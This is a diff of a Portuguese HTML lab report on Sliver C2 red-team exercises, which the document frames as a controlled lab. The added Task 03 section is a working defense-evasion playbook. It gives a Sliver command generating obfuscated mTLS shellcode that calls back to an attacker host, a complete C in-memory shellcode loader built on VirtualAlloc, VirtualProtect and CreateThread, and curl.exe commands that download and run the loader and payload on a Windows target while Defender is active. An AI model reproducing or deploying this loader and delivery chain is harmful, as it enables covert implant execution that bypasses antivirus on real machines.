-          <div class="timeline-marker">4</div>
-          <div class="card timeline-content">
-            <div class="card-title-row">
-              <span class="tag tag-sliver">SLIVER TUNNEL • PIVOTING</span>
-              <h3>Estabelecer o túnel Port Forwarding C2</h3>
-            </div>
-            <p class="step-desc">Encapsula o tráfego da porta <code>127.0.0.1:4444</code> do Kali diretamente para a
-              interface loopback da VM Windows através do canal mTLS:</p>
-            <div class="code-block">
-              <div class="code-header">
-                <span class="lang-label">sliver</span>
-                <button class="copy-btn" data-copy="portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444">
-                  <i data-lucide="copy"></i>
-                  <span>Copiar</span>
-                </button>
+          <!-- Step 4 -->
+          <div class="timeline-item gs-step">
+            <div class="timeline-marker">4</div>
+            <div class="card timeline-content">
+              <div class="card-title-row">
+                <span class="tag tag-sliver">SLIVER TUNNEL • PIVOTING</span>
+                <h3>Estabelecer o túnel Port Forwarding C2</h3>
               </div>
-              <pre><code class="language-bash">portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444</code></pre>
+              <p class="step-desc">Encapsula o tráfego da porta <code>127.0.0.1:4444</code> do Kali diretamente para a
+                interface loopback da VM Windows através do canal mTLS:</p>
+              <div class="code-block">
+                <div class="code-header">
+                  <span class="lang-label">sliver</span>
+                  <button class="copy-btn" data-copy="portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444">
+                    <i data-lucide="copy"></i>
+                    <span>Copiar</span>
+                  </button>
+                </div>
+                <pre><code class="language-bash">portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444</code></pre>
+              </div>
             </div>
           </div>
-        </div>
 
-        <!-- Step 5 -->
-        <div class="timeline-item gs-step">
-          <div class="timeline-marker">5</div>
-          <div class="card timeline-content">
-            <div class="card-title-row">
-              <span class="tag tag-kali">KALI TERMINAL • SCRIPT DE AUTOMAÇÃO</span>
-              <h3>Criar e executar o <code>executar.sh</code> (venv + bypass X11)</h3>
-            </div>
-            <p class="step-desc">Cria o wrapper dentro do diretório do projeto
-              (<code>~/Documentos/Projetos/Doc_Lab_c2/scripts/</code>) para ativar o ambiente virtual, forçar o backend
-              gráfico X11 via <code>QT_QPA_PLATFORM=xcb</code> e iniciar o cliente:</p>
-            <div class="code-block">
-              <div class="code-header">
-                <span class="lang-label">bash • Criação e Execução</span>
-                <button class="copy-btn" data-copy='cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+          <!-- Step 5 -->
+          <div class="timeline-item gs-step">
+            <div class="timeline-marker">5</div>
+            <div class="card timeline-content">
+              <div class="card-title-row">
+                <span class="tag tag-kali">KALI TERMINAL • SCRIPT DE AUTOMAÇÃO</span>
+                <h3>Criar e executar o <code>executar.sh</code> (venv + bypass X11)</h3>
+              </div>
+              <p class="step-desc">Cria o wrapper dentro do diretório do projeto
+                (<code>~/Documentos/Projetos/Doc_Lab_c2/scripts/</code>) para ativar o ambiente virtual, forçar o
+                backend
+                gráfico X11 via <code>QT_QPA_PLATFORM=xcb</code> e iniciar o cliente:</p>
+              <div class="code-block">
+                <div class="code-header">
+                  <span class="lang-label">bash • Criação e Execução</span>
+                  <button class="copy-btn" data-copy='cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
 #!/bin/bash
 cd ~/Documentos/Projetos/Doc_Lab_c2/scripts/
 source venv/bin/activate
@@ -688,11 +717,11 @@ python3 cliente.py
 EOF
 chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
 ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh'>
-                  <i data-lucide="copy"></i>
-                  <span>Copiar</span>
-                </button>
-              </div>
-              <pre><code class="language-bash">cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+                    <i data-lucide="copy"></i>
+                    <span>Copiar</span>
+                  </button>
+                </div>
+                <pre><code class="language-bash">cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
 #!/bin/bash
 cd ~/Documentos/Projetos/Doc_Lab_c2/scripts/
 source venv/bin/activate
@@ -702,94 +731,448 @@ EOF
 
 chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
 ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh</code></pre>
+              </div>
             </div>
           </div>
         </div>
-      </div>
-    </section>
+      </section>
 
-    <!-- Seção 6: Troubleshooting & Contorno -->
-    <section id="troubleshooting" class="doc-section gs-reveal">
-      <div class="section-header">
-        <span class="section-num">06</span>
-        <h2>Troubleshooting & Técnicas de Contorno</h2>
-      </div>
-      <div class="lessons-grid">
-        <div class="card lesson-card">
-          <div class="lesson-icon"><i data-lucide="clock"></i></div>
-          <h3>1. Timeout do Comando <code>execute</code></h3>
-          <p><strong>Sintoma:</strong> O Sliver aborta comandos bloqueantes com <code>DeadlineExceeded</code>.</p>
-          <p class="mt-sm"><strong>Contorno:</strong> Encapsular a chamada em um arquivo <code>.bat</code> invocando
-            <code>start /b</code> e o interpretador sem console <code>pythonw.exe</code>, desacoplando o ciclo de vida
-            do processo.
-          </p>
+      <!-- Seção 6: Troubleshooting & Contorno -->
+      <section id="troubleshooting" class="doc-section gs-reveal">
+        <div class="section-header">
+          <span class="section-num">06</span>
+          <h2>Troubleshooting & Técnicas de Contorno</h2>
         </div>
+        <div class="lessons-grid">
+          <div class="card lesson-card">
+            <div class="lesson-icon"><i data-lucide="clock"></i></div>
+            <h3>1. Timeout do Comando <code>execute</code></h3>
+            <p><strong>Sintoma:</strong> O Sliver aborta comandos bloqueantes com <code>DeadlineExceeded</code>.</p>
+            <p class="mt-sm"><strong>Contorno:</strong> Encapsular a chamada em um arquivo <code>.bat</code> invocando
+              <code>start /b</code> e o interpretador sem console <code>pythonw.exe</code>, desacoplando o ciclo de vida
+              do processo.
+            </p>
+          </div>
 
-        <div class="card lesson-card">
-          <div class="lesson-icon"><i data-lucide="layers-2"></i></div>
-          <h3>2. Isolamento de Sessão (Session 0)</h3>
-          <p><strong>Sintoma:</strong> Captura de tela retorna tela preta ou erro de handle gráfico ao rodar como
-            serviço/SYSTEM.</p>
-          <p class="mt-sm"><strong>Contorno:</strong> Garantir que o <code>agent.exe</code> e o <code>server.py</code>
-            executem no contexto interativo do usuário logado (<code>Sonic</code>), onde o desktop GUI está montado.</p>
+          <div class="card lesson-card">
+            <div class="lesson-icon"><i data-lucide="layers-2"></i></div>
+            <h3>2. Isolamento de Sessão (Session 0)</h3>
+            <p><strong>Sintoma:</strong> Captura de tela retorna tela preta ou erro de handle gráfico ao rodar como
+              serviço/SYSTEM.</p>
+            <p class="mt-sm"><strong>Contorno:</strong> Garantir que o <code>agent.exe</code> e o <code>server.py</code>
+              executem no contexto interativo do usuário logado (<code>Sonic</code>), onde o desktop GUI está montado.
+            </p>
+          </div>
+
+          <div class="card lesson-card">
+            <div class="lesson-icon"><i data-lucide="app-window"></i></div>
+            <h3>3. Bloqueio Gráfico Wayland (Kali)</h3>
+            <p><strong>Sintoma:</strong> O <code>cv2.imshow()</code> falha ao inicializar a janela OpenCV em sessões
+              Wayland modernas.</p>
+            <p class="mt-sm"><strong>Contorno:</strong> Encapsular <code>export QT_QPA_PLATFORM=xcb</code> dentro do
+              script <code>executar.sh</code> junto ao <code>source venv/bin/activate</code> para forçar a camada de
+              compatibilidade X11.</p>
+          </div>
+
+          <div class="card lesson-card">
+            <div class="lesson-icon"><i data-lucide="folder-git-2"></i></div>
+            <h3>4. Bug de Concatenação no Upload</h3>
+            <p><strong>Sintoma:</strong> Caminhos de destino complexos ou relativos falham silenciosamente no comando
+              <code>upload</code>.
+            </p>
+            <p class="mt-sm"><strong>Contorno:</strong> Especificar o caminho absoluto completo com nome curto de
+              arquivo
+              no destino (ex: <code>C:\Users\Sonic\Downloads\server.py</code>).</p>
+          </div>
         </div>
+      </section>
 
-        <div class="card lesson-card">
-          <div class="lesson-icon"><i data-lucide="app-window"></i></div>
-          <h3>3. Bloqueio Gráfico Wayland (Kali)</h3>
-          <p><strong>Sintoma:</strong> O <code>cv2.imshow()</code> falha ao inicializar a janela OpenCV em sessões
-            Wayland modernas.</p>
-          <p class="mt-sm"><strong>Contorno:</strong> Encapsular <code>export QT_QPA_PLATFORM=xcb</code> dentro do
-            script <code>executar.sh</code> junto ao <code>source venv/bin/activate</code> para forçar a camada de
-            compatibilidade X11.</p>
+      <!-- Seção 7: Resultado -->
+      <section id="resultado" class="doc-section gs-reveal">
+        <div class="section-header">
+          <span class="section-num">07</span>
+          <h2>Indicadores de Sucesso Validados</h2>
         </div>
-
-        <div class="card lesson-card">
-          <div class="lesson-icon"><i data-lucide="folder-git-2"></i></div>
-          <h3>4. Bug de Concatenação no Upload</h3>
-          <p><strong>Sintoma:</strong> Caminhos de destino complexos ou relativos falham silenciosamente no comando
-            <code>upload</code>.
-          </p>
-          <p class="mt-sm"><strong>Contorno:</strong> Especificar o caminho absoluto completo com nome curto de arquivo
-            no destino (ex: <code>C:\Users\Sonic\Downloads\server.py</code>).</p>
+        <div class="card result-card">
+          <ul class="check-list">
+            <li>
+              <i data-lucide="check-circle-2"></i>
+              <span>Handshake TCP concluído via túnel C2 (<code>agent.exe</code>) com saída
+                <code>[*] Conectado a 127.0.0.1:4444</code>.</span>
+            </li>
+            <li>
+              <i data-lucide="check-circle-2"></i>
+              <span>Janela <code>Remote Desktop</code> (OpenCV) renderizando o desktop Windows em ~20 FPS sem exposição
+                de
+                portas externas.</span>
+            </li>
+            <li>
+              <i data-lucide="check-circle-2"></i>
+              <span>Eventos de movimento (com throttle de 20ms), cliques esquerdo/direito e teclas validados no
+                alvo.</span>
+            </li>
+          </ul>
         </div>
-      </div>
-    </section>
+      </section>
+      <div id="task-03" class="task-wrapper">
+        <section class="hero">
+          <div class="hero-grid-bg"></div>
+          <div class="container hero-content">
+            <div class="badge gs-hero">
+              <span class="pulse-dot"></span>
+              <span>TASK 03 • RED TEAM / DEFENSIVE LAB REPORT</span>
+            </div>
 
-    <!-- Seção 7: Resultado -->
-    <section id="resultado" class="doc-section gs-reveal">
-      <div class="section-header">
-        <span class="section-num">07</span>
-        <h2>Indicadores de Sucesso Validados</h2>
-      </div>
-      <div class="card result-card">
-        <ul class="check-list">
-          <li>
-            <i data-lucide="check-circle-2"></i>
-            <span>Handshake TCP concluído via túnel C2 (<code>agent.exe</code>) com saída
-              <code>[*] Conectado a 127.0.0.1:4444</code>.</span>
-          </li>
-          <li>
-            <i data-lucide="check-circle-2"></i>
-            <span>Janela <code>Remote Desktop</code> (OpenCV) renderizando o desktop Windows em ~20 FPS sem exposição de
-              portas externas.</span>
-          </li>
-          <li>
-            <i data-lucide="check-circle-2"></i>
-            <span>Eventos de movimento (com throttle de 20ms), cliques esquerdo/direito e teclas validados no
-              alvo.</span>
-          </li>
-        </ul>
-      </div>
-    </section>
+            <h1 class="hero-title gs-hero">
+              Evasão de Defesa & Execução em Memória <span class="gradient-text">(Shellcode + Loader C)</span>
+            </h1>
 
-  </main>
+            <p class="hero-subtitle gs-hero">
+              Desacoplamento da carga útil ofuscada (<code>payload.bin</code> sem cabeçalho PE) e alocação dinâmica em
+              memória virtual via Win32 API (<code>loader.exe</code>), contornando a detecção estática do Windows
+              Defender
+              e
+              estabelecendo a sessão <code>SURE_SHIN</code>.
+            </p>
+
+            <!-- Diagrama Interativo de Topologia -->
+            <div class="topology-card gs-hero">
+              <div class="node">
+                <div class="node-icon attacker"><i data-lucide="cpu"></i></div>
+                <div class="node-info">
+                  <span class="node-label">STAGING & COMPILAÇÃO (MinGW)</span>
+                  <strong>Kali Linux</strong>
+                  <code>10.0.0.9 • http.server :8000</code>
+                </div>
+              </div>
+
+              <div class="tunnel-line">
+                <div class="packet"></div>
+                <span class="tunnel-tag"><i data-lucide="shield-check"></i> VirtualAlloc ➔ mTLS :8888</span>
+              </div>
+
+              <div class="node">
+                <div class="node-icon target"><i data-lucide="monitor"></i></div>
+                <div class="node-info">
+                  <span class="node-label">ALVO (Defender Ativo • RAM)</span>
+                  <strong>Windows 10</strong>
+                  <code>DESKTOP-EB234RV • SURE_SHIN</code>
+                </div>
+              </div>
+            </div>
+
+            <div class="hero-actions gs-hero">
+              <a href="#task03-codigo" class="btn-primary">
+                <i data-lucide="code-2"></i>
+                <span>Inspecionar Loader em C</span>
+              </a>
+              <button class="btn-secondary"
+                data-copy="generate --mtls 10.0.0.9:8888 --os windows --arch amd64 --format shellcode --shellcode-compress --shellcode-entropy 3 --save /tmp/bypass.bin && cp /tmp/bypass.bin ~/Documentos/Projetos/Doc_Lab_c2/scripts/payload.bin && x86_64-w64-mingw32-gcc ~/Documentos/Projetos/Doc_Lab_c2/scripts/loader.c -o ~/Documentos/Projetos/Doc_Lab_c2/scripts/loader.exe -mwindows">
+                <i data-lucide="clipboard-list"></i>
+                <span>Copiar Playbook Task 03</span>
+              </button>
+            </div>
+          </div>
+        </section>
+      </div>
+      <!-- Conteúdo Principal da Task 03 -->
+      <main class="container main-content">
+
+        <!-- Seção 01: Arquitetura de Evasão -->
+        <section id="task03-arquitetura" class="doc-section gs-reveal">
+          <div class="section-header">
+            <span class="section-num">01</span>
+            <h2>Arquitetura de Evasão & Execução em Memória</h2>
+          </div>
+          <div class="card">
+            <p>
+              Enquanto as Tasks 01 e 02 validaram a persistência mTLS e o controle remoto visual, executáveis nativos
+              (<code>.exe</code>) gerados diretamente pelo C2 são bloqueados pela análise estática de assinaturas do
+              Windows
+              Defender. Nesta etapa, implementamos uma arquitetura de <strong>execução em memória (In-Memory
+                Execution)</strong>
+              separando a carga útil ofuscada de um carregador compilado em C.
+            </p>
+
+            <!-- Callout: Payload Final vs Loader -->
+            <div class="callout-info" style="margin-top: 1.25rem; margin-bottom: 0;">
+              <i data-lucide="layers"></i>
+              <div>
+                <strong>Arquitetura Desacoplada — Payload Final vs. Loader:</strong>
+                <br>• <strong>Payload Final (<code>payload.bin</code>):</strong> Contém as instruções brutas do implante
+                Sliver (shellcode) comprimidas e com alta entropia. Por não possuir cabeçalho executável do Windows
+                (PE),
+                não é reconhecido como programa pelo antivírus em repouso no disco.
+                <br>• <strong>Loader (<code>loader.exe</code>):</strong> Binário executável benigno compilado via MinGW.
+                Sua
+                única função é ler os bytes do arquivo externo, alocar uma região de memória virtual no processo,
+                alterar as
+                permissões para execução e disparar uma thread nativa.
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- Seção 02: Geração do Payload Ofuscado -->
+        <section id="task03-payload" class="doc-section gs-reveal">
+          <div class="section-header">
+            <span class="section-num">02</span>
+            <h2>Geração do Payload Ofuscado (Remoção de Cabeçalho PE)</h2>
+          </div>
+          <div class="card">
+            <p class="step-desc">
+              No console do Sliver C2, geramos o implante no formato <code>shellcode</code> com compressão e aumento de
+              entropia para impedir a criação de assinaturas estáticas baseadas em padrões de bytes:
+            </p>
+
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">sliver • Geração do Shellcode Ofuscado</span>
+                <button class="copy-btn"
+                  data-copy="generate --mtls 10.0.0.9:8888 --os windows --arch amd64 --format shellcode --shellcode-compress --shellcode-entropy 3 --save /tmp/bypass.bin">
+                  <i data-lucide="copy"></i>
+                  <span>Copiar Comando</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">generate --mtls 10.0.0.9:8888 --os windows --arch amd64 --format shellcode --shellcode-compress --shellcode-entropy 3 --save /tmp/bypass.bin</code></pre>
+            </div>
+
+            <ul class="check-list" style="margin-top: 1.25rem;">
+              <li>
+                <i data-lucide="file-x-2"></i>
+                <span><code>--format shellcode</code>: Remove o cabeçalho PE (Portable Executable), eliminando a
+                  estrutura padrão
+                  inspecionada por scanners estáticos no Windows.</span>
+              </li>
+              <li>
+                <i data-lucide="shuffle"></i>
+                <span><code>--shellcode-compress --shellcode-entropy 3</code>: Aplica compressão e embaralhamento de
+                  bytes
+                  para quebrar assinaturas conhecidas do framework.</span>
+              </li>
+            </ul>
+          </div>
+        </section>
+
+        <!-- Seção 03: Criação e Compilação do Loader em C (Refatorado com main + CreateThread) -->
+        <section id="task03-codigo" class="doc-section gs-reveal">
+          <div class="section-header">
+            <span class="section-num">03</span>
+            <h2>Criação e Compilação do Loader em C (Win32 API)</h2>
+          </div>
+
+          <div class="card">
+            <div class="panel-meta">
+              <div>
+                <span class="tag tag-win">WIN32 MEMORY LOADER</span>
+                <h3>Carregador Dinâmico em Memória (<code>loader.c</code>)</h3>
+                <p class="step-desc">
+                  Como o shellcode puro não é executado diretamente pelo sistema operacional, desenvolvemos o
+                  <code>loader.c</code> utilizando <code>main()</code> e chamadas nativas da API do Windows
+                  (<code>VirtualAlloc</code>, <code>VirtualProtect</code> e <code>CreateThread</code>) para carregar o
+                  binário na memória RAM.
+                </p>
+              </div>
+            </div>
+
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">c • ~/Documentos/Projetos/Doc_Lab_c2/scripts/loader.c</span>
+                <button class="copy-btn" data-copy-target="code-loader-c">
+                  <i data-lucide="copy"></i>
+                  <span>Copiar Código</span>
+                </button>
+              </div>
+              <pre><code id="code-loader-c" class="language-c">#include &lt;windows.h&gt;
+#include &lt;stdio.h&gt;
+
+int main() {
+    FILE *f = fopen("payload.bin", "rb");
+    if (!f) return 1;
+
+    fseek(f, 0, SEEK_END);
+    long size = ftell(f);
+    rewind(f);
+
+    unsigned char *buf = (unsigned char *)malloc(size);
+    fread(buf, 1, size, f);
+    fclose(f);
+
+    void *mem = VirtualAlloc(0, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (mem == NULL) return 1;
+
+    memcpy(mem, buf, size);
+
+    DWORD old;
+    VirtualProtect(mem, size, PAGE_EXECUTE_READ, &amp;old);
+
+    HANDLE hThread = CreateThread(0, 0, (LPTHREAD_START_ROUTINE)mem, 0, 0, 0);
+    if (hThread) {
+        WaitForSingleObject(hThread, INFINITE);
+    }
+
+    return 0;
+}</code></pre>
+            </div>
+
+            <div class="callout-warn" style="margin-top: 1.25rem;">
+              <i data-lucide="terminal"></i>
+              <div>
+                <strong>Compilação Cruzada no Kali Linux (MinGW-w64):</strong> A flag <code>-mwindows</code> instrui o
+                compilador a gerar um subsistema gráfico Win32, ocultando a janela preta do console durante a execução
+                na VM
+                alvo.
+              </div>
+            </div>
+
+            <div class="code-block" style="margin-top: 1rem;">
+              <div class="code-header">
+                <span class="lang-label">bash • Compilação com MinGW-w64</span>
+                <button class="copy-btn" data-copy="x86_64-w64-mingw32-gcc loader.c -o loader.exe -mwindows">
+                  <i data-lucide="copy"></i>
+                  <span>Copiar Comando</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">x86_64-w64-mingw32-gcc loader.c -o loader.exe -mwindows</code></pre>
+            </div>
+          </div>
+        </section>
+
+        <!-- Seção 04: Execução e Validação do Bypass -->
+        <section id="task03-execucao" class="doc-section gs-reveal">
+          <div class="section-header">
+            <span class="section-num">04</span>
+            <h2>Playbook de Execução & Validação do Bypass</h2>
+          </div>
+
+          <div class="timeline">
+            <!-- Step 1 -->
+            <div class="timeline-item gs-step">
+              <div class="timeline-marker">1</div>
+              <div class="card timeline-content">
+                <div class="card-title-row">
+                  <span class="tag tag-kali">KALI TERMINAL • STAGING & HTTP SERVER</span>
+                  <h3>Preparar artefatos e iniciar entrega web</h3>
+                </div>
+                <p class="step-desc">Copia o shellcode gerado para o diretório de scripts como <code>payload.bin</code>,
+                  compila o <code>loader.exe</code> e disponibiliza os dois arquivos via servidor HTTP temporário:</p>
+                <div class="code-block">
+                  <div class="code-header">
+                    <span class="lang-label">bash</span>
+                    <button class="copy-btn"
+                      data-copy="cp /tmp/bypass.bin ~/Documentos/Projetos/Doc_Lab_c2/scripts/payload.bin && cd ~/Documentos/Projetos/Doc_Lab_c2/scripts && x86_64-w64-mingw32-gcc loader.c -o loader.exe -mwindows && python3 -m http.server 8000">
+                      <i data-lucide="copy"></i>
+                      <span>Copiar</span>
+                    </button>
+                  </div>
+                  <pre><code class="language-bash">cp /tmp/bypass.bin ~/Documentos/Projetos/Doc_Lab_c2/scripts/payload.bin
+cd ~/Documentos/Projetos/Doc_Lab_c2/scripts
+x86_64-w64-mingw32-gcc loader.c -o loader.exe -mwindows
+python3 -m http.server 8000</code></pre>
+                </div>
+              </div>
+            </div>
+
+            <!-- Step 2 -->
+            <div class="timeline-item gs-step">
+              <div class="timeline-marker">2</div>
+              <div class="card timeline-content">
+                <div class="card-title-row">
+                  <span class="tag tag-win">VM WINDOWS 10 • EXECUÇÃO EM MEMÓRIA</span>
+                  <h3>Transferir e executar o <code>loader.exe</code> com Defender ativo</h3>
+                </div>
+                <p class="step-desc">Na VM Windows 10 (<code>DESKTOP-EB234RV</code>) com a proteção em tempo real
+                  ativada,
+                  baixa <code>loader.exe</code> e <code>payload.bin</code> na mesma pasta e dispara o carregador:</p>
+                <div class="code-block">
+                  <div class="code-header">
+                    <span class="lang-label">powershell • VM Windows</span>
+                    <button class="copy-btn"
+                      data-copy="curl.exe -O http://10.0.0.9:8000/loader.exe; curl.exe -O http://10.0.0.9:8000/payload.bin; .\loader.exe">
+                      <i data-lucide="copy"></i>
+                      <span>Copiar</span>
+                    </button>
+                  </div>
+                  <pre><code class="language-bash">curl.exe -O http://10.0.0.9:8000/loader.exe
+curl.exe -O http://10.0.0.9:8000/payload.bin
+.\loader.exe</code></pre>
+                </div>
+              </div>
+            </div>
+
+            <!-- Step 3 -->
+            <div class="timeline-item gs-step">
+              <div class="timeline-marker">3</div>
+              <div class="card timeline-content">
+                <div class="card-title-row">
+                  <span class="tag tag-sliver">SLIVER CONSOLE • SESSÃO ATIVA</span>
+                  <h3>Confirmar retorno da sessão mTLS (<code>SURE_SHIN</code>)</h3>
+                </div>
+                <p class="step-desc">O alocador lê o shellcode em memória, altera a permissão da página de
+                  <code>PAGE_READWRITE</code> para <code>PAGE_EXECUTE_READ</code> e inicia a thread sem disparar alertas
+                  no
+                  antivírus, estabelecendo conexão imediata na porta <code>8888</code>:
+                </p>
+                <div class="code-block">
+                  <div class="code-header">
+                    <span class="lang-label">sliver</span>
+                    <button class="copy-btn" data-copy="sessions">
+                      <i data-lucide="copy"></i>
+                      <span>Copiar</span>
+                    </button>
+                  </div>
+                  <pre><code class="language-bash">sessions</code></pre>
+                </div>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- Seção 05: Indicadores de Sucesso -->
+        <section id="task03-resultado" class="doc-section gs-reveal">
+          <div class="section-header">
+            <span class="section-num">05</span>
+            <h2>Indicadores de Sucesso Validados (Task 03)</h2>
+          </div>
+          <div class="card result-card">
+            <ul class="check-list">
+              <li>
+                <i data-lucide="check-circle-2"></i>
+                <span>Artefatos <code>loader.exe</code> e <code>payload.bin</code> gravados em disco na VM Windows 10
+                  sem
+                  bloqueio ou quarentena do Windows Defender.</span>
+              </li>
+              <li>
+                <i data-lucide="check-circle-2"></i>
+                <span>Execução silenciosa em memória (sem janela de prompt) utilizando <code>main()</code>,
+                  <code>VirtualAlloc</code>, <code>VirtualProtect</code> e <code>CreateThread</code>.</span>
+              </li>
+              <li>
+                <i data-lucide="check-circle-2"></i>
+                <span>Sessão mTLS (<code>SURE_SHIN</code>) estabelecida instantaneamente no servidor Sliver
+                  (<code>10.0.0.9:8888</code>).</span>
+              </li>
+            </ul>
+          </div>
+        </section>
+
+      </main>
+  </div>
+
+  <hr class="task-separator">
+
+  <!-- ===================================================================== -->
+  <!-- TASK 03: COLE O CONTEÚDO DA TASK 03 AQUI DENTRO                       -->
+  <!-- ===================================================================== -->
+  <div id="task-03" class="task-wrapper">
+    <!-- COLE AQUI O HERO E O MAIN DA TASK 03 -->
+  </div>
 
   <!-- Footer -->
   <footer class="footer">
     <div class="container footer-inner">
       <span>KALI SONIC // Relatório Técnico de Laboratório Controlado</span>
-      <span class="mono">Task 02 • Sliver C2 + Python</span>
+      <span class="mono">Task 02 & Task 03 • Sliver C2</span>
     </div>
   </footer>
 
@@ -799,6 +1182,7 @@ chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
   <!-- Prism.js Core & Languages -->
   <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-python.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-c.min.js"></script>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-bash.min.js"></script>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-batch.min.js"></script>
 
@@ -808,6 +1192,45 @@ chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
 
   <!-- Script Principal -->
   <script src="./js/script.js"></script>
+
+  <!-- Controle de Ancoragem e Estado Ativo entre Tasks -->
+  <script>
+    document.addEventListener('DOMContentLoaded', () => {
+      const taskPills = document.querySelectorAll('[data-task-nav]');
+      const taskSections = document.querySelectorAll('.task-wrapper');
+
+      function setActivePill(targetId) {
+        taskPills.forEach(pill => {
+          pill.classList.toggle('active', pill.getAttribute('href') === `#${targetId}`);
+        });
+      }
+
+      taskPills.forEach(pill => {
+        pill.addEventListener('click', (e) => {
+          const hash = pill.getAttribute('href');
+          if (hash && hash.startsWith('#')) {
+            const target = document.querySelector(hash);
+            if (target) {
+              e.preventDefault();
+              target.scrollIntoView({ behavior: 'smooth', block: 'start' });
+              history.replaceState(null, '', hash);
+              setActivePill(target.id);
+            }
+          }
+        });
+      });
+
+      const observer = new IntersectionObserver((entries) => {
+        entries.forEach(entry => {
+          if (entry.isIntersecting) {
+            setActivePill(entry.target.id);
+          }
+        });
+      }, { rootMargin: '-25% 0px -65% 0px' });
+
+      taskSections.forEach(sec => observer.observe(sec));
+    });
+  </script>
 </body>
 
 </html>
